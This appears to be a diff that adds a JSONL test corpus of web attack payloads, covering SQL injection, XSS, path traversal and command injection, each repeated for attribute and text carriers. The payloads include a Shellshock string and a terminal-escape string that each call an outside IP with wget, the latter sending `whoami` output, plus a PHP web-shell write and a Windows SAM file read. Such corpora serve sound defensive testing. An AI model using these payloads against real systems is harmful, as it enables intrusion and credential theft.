@@ -1,0 +1,80 @@
+{"id": "axa0-attr-sqli-0933fb66", "family": "sqli", "carrier": "attr", "payload": "\"-\""}
+{"id": "axa0-text-sqli-0933fb66", "family": "sqli", "carrier": "text", "payload": "\"-\""}
+{"id": "axa0-attr-sqli-6e47f23b", "family": "sqli", "carrier": "attr", "payload": "admin\" or \"1\"=\"1\"#"}
+{"id": "axa0-text-sqli-6e47f23b", "family": "sqli", "carrier": "text", "payload": "admin\" or \"1\"=\"1\"#"}
+{"id": "axa0-attr-sqli-8c187a93", "family": "sqli", "carrier": "attr", "payload": "admin\") or \"1\"=\"1\"#"}
+{"id": "axa0-text-sqli-8c187a93", "family": "sqli", "carrier": "text", "payload": "admin\") or \"1\"=\"1\"#"}
+{"id": "axa0-attr-sqli-a2035700", "family": "sqli", "carrier": "attr", "payload": "admin\") or (\"1\"=\"1"}
+{"id": "axa0-text-sqli-a2035700", "family": "sqli", "carrier": "text", "payload": "admin\") or (\"1\"=\"1"}
+{"id": "axa0-attr-sqli-bd5671f5", "family": "sqli", "carrier": "attr", "payload": "admin') or '1'='1'/*"}
+{"id": "axa0-text-sqli-bd5671f5", "family": "sqli", "carrier": "text", "payload": "admin') or '1'='1'/*"}
+{"id": "axa0-attr-sqli-bde4f6b2", "family": "sqli", "carrier": "attr", "payload": "admin\") or (\"1\"=\"1\"/*"}
+{"id": "axa0-text-sqli-bde4f6b2", "family": "sqli", "carrier": "text", "payload": "admin\") or (\"1\"=\"1\"/*"}
+{"id": "axa0-attr-sqli-c6072953", "family": "sqli", "carrier": "attr", "payload": "admin\") or (\"1\"=\"1\"#"}
+{"id": "axa0-text-sqli-c6072953", "family": "sqli", "carrier": "text", "payload": "admin\") or (\"1\"=\"1\"#"}
+{"id": "axa0-attr-sqli-daa646a8", "family": "sqli", "carrier": "attr", "payload": "' or ''*'"}
+{"id": "axa0-text-sqli-daa646a8", "family": "sqli", "carrier": "text", "payload": "' or ''*'"}
+{"id": "axa0-attr-sqli-e0ed04bd", "family": "sqli", "carrier": "attr", "payload": "') or ('x')=('x"}
+{"id": "axa0-text-sqli-e0ed04bd", "family": "sqli", "carrier": "text", "payload": "') or ('x')=('x"}
+{"id": "axa0-attr-sqli-eb3ff328", "family": "sqli", "carrier": "attr", "payload": "\" or \"\" \""}
+{"id": "axa0-text-sqli-eb3ff328", "family": "sqli", "carrier": "text", "payload": "\" or \"\" \""}
+{"id": "axa0-attr-xss-369d0b75", "family": "xss", "carrier": "attr", "payload": "<tr draggable=\"true\" ondragend=\"alert(1)\">test</tr>"}
+{"id": "axa0-text-xss-369d0b75", "family": "xss", "carrier": "text", "payload": "<tr draggable=\"true\" ondragend=\"alert(1)\">test</tr>"}
+{"id": "axa0-attr-xss-545d1ff8", "family": "xss", "carrier": "attr", "payload": "<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><sub id=x style=\"position:absolute;\" onanimationcancel=\"alert(1)\"></sub>"}
+{"id": "axa0-text-xss-545d1ff8", "family": "xss", "carrier": "text", "payload": "<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><sub id=x style=\"position:absolute;\" onanimationcancel=\"alert(1)\"></sub>"}
+{"id": "axa0-attr-xss-56083d09", "family": "xss", "carrier": "attr", "payload": "<style>@keyframes x{}</style><samp style=\"animation-name:x\" onanimationstart=\"alert(1)\"></samp>"}
+{"id": "axa0-text-xss-56083d09", "family": "xss", "carrier": "text", "payload": "<style>@keyframes x{}</style><samp style=\"animation-name:x\" onanimationstart=\"alert(1)\"></samp>"}
+{"id": "axa0-attr-xss-784791cd", "family": "xss", "carrier": "attr", "payload": "<style>:target {color: red;}</style><td id=x style=\"transition:color 10s\" ontransitioncancel=alert(1)></td>"}
+{"id": "axa0-text-xss-784791cd", "family": "xss", "carrier": "text", "payload": "<style>:target {color: red;}</style><td id=x style=\"transition:color 10s\" ontransitioncancel=alert(1)></td>"}
+{"id": "axa0-attr-xss-84f65a00", "family": "xss", "carrier": "attr", "payload": "<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><dfn id=x style=\"position:absolute;\" onanimationcancel=\"alert(1)\"></dfn>"}
+{"id": "axa0-text-xss-84f65a00", "family": "xss", "carrier": "text", "payload": "<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><dfn id=x style=\"position:absolute;\" onanimationcancel=\"alert(1)\"></dfn>"}
+{"id": "axa0-attr-xss-8f5b4e90", "family": "xss", "carrier": "attr", "payload": "<tfoot onmouseout=\"alert(1)\">test</tfoot>"}
+{"id": "axa0-text-xss-8f5b4e90", "family": "xss", "carrier": "text", "payload": "<tfoot onmouseout=\"alert(1)\">test</tfoot>"}
+{"id": "axa0-attr-xss-9d9144c5", "family": "xss", "carrier": "attr", "payload": "<style>@keyframes x{}</style><div style=\"animation-name:x\" onanimationend=\"alert(1)\"></div>"}
+{"id": "axa0-text-xss-9d9144c5", "family": "xss", "carrier": "text", "payload": "<style>@keyframes x{}</style><div style=\"animation-name:x\" onanimationend=\"alert(1)\"></div>"}
+{"id": "axa0-attr-xss-e0e52a03", "family": "xss", "carrier": "attr", "payload": "<p onclick=\"alert(1)\">test</p>"}
+{"id": "axa0-text-xss-e0e52a03", "family": "xss", "carrier": "text", "payload": "<p onclick=\"alert(1)\">test</p>"}
+{"id": "axa0-attr-xss-eb4cfe84", "family": "xss", "carrier": "attr", "payload": "<input type=image onloadstart=alert(1) src=validimage.png>"}
+{"id": "axa0-text-xss-eb4cfe84", "family": "xss", "carrier": "text", "payload": "<input type=image onloadstart=alert(1) src=validimage.png>"}
+{"id": "axa0-attr-xss-ffb57ed3", "family": "xss", "carrier": "attr", "payload": "<header id=x tabindex=1 ondeactivate=alert(1)></header><input id=y autofocus>"}
+{"id": "axa0-text-xss-ffb57ed3", "family": "xss", "carrier": "text", "payload": "<header id=x tabindex=1 ondeactivate=alert(1)></header><input id=y autofocus>"}
+{"id": "axa0-attr-path-traversal-1ec1b09a", "family": "path-traversal", "carrier": "attr", "payload": "..\\..\\\\..\\..\\\\..\\boot.ini"}
+{"id": "axa0-text-path-traversal-1ec1b09a", "family": "path-traversal", "carrier": "text", "payload": "..\\..\\\\..\\..\\\\..\\boot.ini"}
+{"id": "axa0-attr-path-traversal-2aa7f02e", "family": "path-traversal", "carrier": "attr", "payload": "/../..//../..///boot.ini"}
+{"id": "axa0-text-path-traversal-2aa7f02e", "family": "path-traversal", "carrier": "text", "payload": "/../..//../..///boot.ini"}
+{"id": "axa0-attr-path-traversal-556a4824", "family": "path-traversal", "carrier": "attr", "payload": "..%255c..%255c..%255c..%255c..%255c..%255cboot.ini%00index.html"}
+{"id": "axa0-text-path-traversal-556a4824", "family": "path-traversal", "carrier": "text", "payload": "..%255c..%255c..%255c..%255c..%255c..%255cboot.ini%00index.html"}
+{"id": "axa0-attr-path-traversal-921f3d78", "family": "path-traversal", "carrier": "attr", "payload": "/%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%afboot.ini"}
+{"id": "axa0-text-path-traversal-921f3d78", "family": "path-traversal", "carrier": "text", "payload": "/%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%afboot.ini"}
+{"id": "axa0-attr-path-traversal-9a36aadc", "family": "path-traversal", "carrier": "attr", "payload": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA/../../../../../../..//etc/passwd"}
+{"id": "axa0-text-path-traversal-9a36aadc", "family": "path-traversal", "carrier": "text", "payload": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA/../../../../../../..//etc/passwd"}
+{"id": "axa0-attr-path-traversal-a605a9c3", "family": "path-traversal", "carrier": "attr", "payload": "%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f/etc/passwd;index.html"}
+{"id": "axa0-text-path-traversal-a605a9c3", "family": "path-traversal", "carrier": "text", "payload": "%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f/etc/passwd;index.html"}
+{"id": "axa0-attr-path-traversal-c5d7df2b", "family": "path-traversal", "carrier": "attr", "payload": "..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f/etc/passwd%00index.html"}
+{"id": "axa0-text-path-traversal-c5d7df2b", "family": "path-traversal", "carrier": "text", "payload": "..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f/etc/passwd%00index.html"}
+{"id": "axa0-attr-path-traversal-d0149f94", "family": "path-traversal", "carrier": "attr", "payload": "/.\\..\\.\\..\\.\\..\\boot.ini"}
+{"id": "axa0-text-path-traversal-d0149f94", "family": "path-traversal", "carrier": "text", "payload": "/.\\..\\.\\..\\.\\..\\boot.ini"}
+{"id": "axa0-attr-path-traversal-f51c297b", "family": "path-traversal", "carrier": "attr", "payload": "%2e%68%74%61%63%63%65%73%73"}
+{"id": "axa0-text-path-traversal-f51c297b", "family": "path-traversal", "carrier": "text", "payload": "%2e%68%74%61%63%63%65%73%73"}
+{"id": "axa0-attr-path-traversal-f8eebd5c", "family": "path-traversal", "carrier": "attr", "payload": "..%2f..%2f..%2f..%2f..%2f..%2f..%2f/etc/passwd%00index.html"}
+{"id": "axa0-text-path-traversal-f8eebd5c", "family": "path-traversal", "carrier": "text", "payload": "..%2f..%2f..%2f..%2f..%2f..%2f..%2f/etc/passwd%00index.html"}
+{"id": "axa0-attr-command-injection-029d9cca", "family": "command-injection", "carrier": "attr", "payload": "dir C:\\Documents and Settings\\*"}
+{"id": "axa0-text-command-injection-029d9cca", "family": "command-injection", "carrier": "text", "payload": "dir C:\\Documents and Settings\\*"}
+{"id": "axa0-attr-command-injection-05bbe7a8", "family": "command-injection", "carrier": "attr", "payload": "|| perl -e 'print \"X\"x4096'"}
+{"id": "axa0-text-command-injection-05bbe7a8", "family": "command-injection", "carrier": "text", "payload": "|| perl -e 'print \"X\"x4096'"}
+{"id": "axa0-attr-command-injection-1b8cf3ce", "family": "command-injection", "carrier": "attr", "payload": "eval('pwd')"}
+{"id": "axa0-text-command-injection-1b8cf3ce", "family": "command-injection", "carrier": "text", "payload": "eval('pwd')"}
+{"id": "axa0-attr-command-injection-227cb8a4", "family": "command-injection", "carrier": "attr", "payload": "echo \"<?php system($_GET['cmd']); ?>\" > cmd.php"}
+{"id": "axa0-text-command-injection-227cb8a4", "family": "command-injection", "carrier": "text", "payload": "echo \"<?php system($_GET['cmd']); ?>\" > cmd.php"}
+{"id": "axa0-attr-command-injection-77c3ff65", "family": "command-injection", "carrier": "attr", "payload": "\\n\\033[2wget http://135.23.158.130/.testing/term_escape.txt?vuln=2?user=\\`whoami\\`"}
+{"id": "axa0-text-command-injection-77c3ff65", "family": "command-injection", "carrier": "text", "payload": "\\n\\033[2wget http://135.23.158.130/.testing/term_escape.txt?vuln=2?user=\\`whoami\\`"}
+{"id": "axa0-attr-command-injection-b810e30e", "family": "command-injection", "carrier": "attr", "payload": "system('sleep 5');"}
+{"id": "axa0-text-command-injection-b810e30e", "family": "command-injection", "carrier": "text", "payload": "system('sleep 5');"}
+{"id": "axa0-attr-command-injection-cfb6b9f0", "family": "command-injection", "carrier": "attr", "payload": "() { :;}; wget http://135.23.158.130/.testing/shellshock.txt?vuln=11"}
+{"id": "axa0-text-command-injection-cfb6b9f0", "family": "command-injection", "carrier": "text", "payload": "() { :;}; wget http://135.23.158.130/.testing/shellshock.txt?vuln=11"}
+{"id": "axa0-attr-command-injection-dc2932d5", "family": "command-injection", "carrier": "attr", "payload": "& dir C:\\Documents and Settings\\*"}
+{"id": "axa0-text-command-injection-dc2932d5", "family": "command-injection", "carrier": "text", "payload": "& dir C:\\Documents and Settings\\*"}
+{"id": "axa0-attr-command-injection-ecb32a80", "family": "command-injection", "carrier": "attr", "payload": "; type %SYSTEMROOT%\\repair\\SAM"}
+{"id": "axa0-text-command-injection-ecb32a80", "family": "command-injection", "carrier": "text", "payload": "; type %SYSTEMROOT%\\repair\\SAM"}
+{"id": "axa0-attr-command-injection-f48aa068", "family": "command-injection", "carrier": "attr", "payload": "& id"}
+{"id": "axa0-text-command-injection-f48aa068", "family": "command-injection", "carrier": "text", "payload": "& id"}
